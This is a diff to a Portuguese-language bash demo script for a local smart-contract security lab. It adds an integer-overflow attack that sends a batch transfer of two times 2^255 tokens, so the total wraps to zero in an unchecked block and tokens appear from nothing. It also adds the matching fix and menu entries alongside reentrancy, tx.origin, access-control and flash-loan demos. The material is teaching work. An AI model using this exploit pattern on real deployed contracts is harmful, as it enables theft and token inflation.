@@ -111,7 +111,8 @@ init_targets() {
   TARGET[txorigin]="$(addr TxOriginWallet)"
   TARGET[treasury]="$(addr UnprotectedTreasury)"
   TARGET[flash]="$(addr LendingPoolVulnerable)"
-  local k; for k in reentrancy txorigin treasury flash; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  TARGET[overflow]="$(addr UncheckedBatchToken)"
+  local k; for k in reentrancy txorigin treasury flash overflow; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
@@ -182,6 +183,21 @@ atk_flash() {
   echo "  Liquidez do pool DEPOIS: $(pool_liq "$pool")   | lucro do atacante: $(tok "$tka" "$ATTACKER")"
 }
 
+atk_overflow() {
+  mark critica "Ataque: overflow em unchecked" "iniciado pelo demo.sh"
+  local t="${TARGET[overflow]}" r1 r2 half=57896044618658097711785492504343953926634992332820282019728792003956564819968 bal
+  [ "$t" != null ] || { echo "  Sem UncheckedBatchToken no deploy: rode o ./lab/lab.sh de novo (opcao r aqui reimplanta)."; return 0; }
+  # receptores novos a cada ataque: o `balanceOf += valor` e checado, entao reusar um receptor estouraria na 2a vez
+  r1="$(cast to-check-sum-address "0x$(cast keccak "r1-$RANDOM-$(date +%s%N)" | tail -c 41)")"; r2="$(cast to-check-sum-address "0x$(cast keccak "r2-$RANDOM-$(date +%s%N)" | tail -c 41)")"
+  bal() { cast call "$t" 'balanceOf(address)(uint256)' "$1" --rpc-url "$RPC_URL" | awk '{print $1}'; }
+  echo "  Alvo (${KIND[overflow]}): $t"
+  echo "  Saldo do atacante ANTES: $(bal "$ATTACKER") | receptor 1: $(bal "$r1")"
+  echo "  Atacante (saldo 0) manda lote de 2 receptores x 2^255. Total = 2^256, que vira 0 no unchecked..."
+  send "$ATTACKER_KEY" "$t" 'batchTransfer(address[],uint256)' "[$r1,$r2]" "$half" || true
+  echo "  Saldo do atacante DEPOIS: $(bal "$ATTACKER") | receptor 1: $(bal "$r1")"
+  echo "  (vulneravel: receptor 1 ganha 2^255 do nada. corrigido: transacao REVERTIDA, Panic 0x11)"
+}
+
 # --- 3) Corrigir: implantar a versao corrigida e migrar os fundos ---------------
 fix() {
   mark info "Correcao aplicada" "versao corrigida implantada pelo demo.sh"
@@ -208,6 +224,9 @@ fix() {
       if [ "$v" = 0 ] || ! send "$w" "$old" 'withdrawAll()'; then v=0; echo "     Nada recuperado (tarde demais?)."; fi
       echo "  2) Implanta a tesouraria corrigida (onlyOwner) com os fundos..."
       new="$(deploy src/fixed/UnprotectedTreasuryFixed.sol:UnprotectedTreasuryFixed "$w" "$v")" || return 0 ;;
+    overflow)
+      new="$(addr UncheckedBatchTokenFixed)"
+      echo "  O token passa a ser a versao sem unchecked (ja implantada pelo lab.sh)." ;;
     flash)
       new="$(addr LendingPoolFixed)"
       echo "  O protocolo passa a usar o pool com oraculo externo (ja implantado pelo lab.sh)." ;;
@@ -228,7 +247,7 @@ submenu() { # <chave> <titulo> <funcao-de-ataque>
     read -r -p "Opcao: " opt || return 0
     case "$opt" in
       1)
-        if [ "$k" = flash ]; then echo "  Sem wallet vitima aqui: o alvo e o pool do protocolo."; else prepare "$k"; fi ;;
+        if [ "$k" = flash ] || [ "$k" = overflow ]; then echo "  Sem wallet vitima aqui: o alvo ja existe no deploy do lab."; else prepare "$k"; fi ;;
       2) "$3" ;;
       3) fix "$k" ;;
       4) return 0 ;;
@@ -263,8 +282,9 @@ while true; do
  2) tx.origin / phishing   (carteira esvaziada pela vitima)
  3) Sem controle de acesso (tesouraria esvaziada por qualquer um)
  4) Flash loan + oraculo   (pool de emprestimo drenado)
- 5) Restaurar estado inicial (reimplanta os contratos)
- 6) Sair
+ 5) Overflow em unchecked  (tokens criados do nada)
+ r) Restaurar estado inicial (reimplanta os contratos)
+ s) Sair
 ---------------------------------------
 EOF
   read -r -p "Opcao: " opt || break
@@ -273,8 +293,9 @@ EOF
     2) submenu txorigin "TX.ORIGIN / PHISHING" atk_txorigin ;;
     3) submenu treasury "SEM CONTROLE DE ACESSO" atk_treasury ;;
     4) submenu flash "FLASH LOAN + ORACULO" atk_flash ;;
-    5) restore ;;
-    6) break ;;
+    5) submenu overflow "OVERFLOW EM UNCHECKED" atk_overflow ;;
+    r) restore ;;
+    s) break ;;
     *) echo "Opcao invalida." ;;
   esac
 done
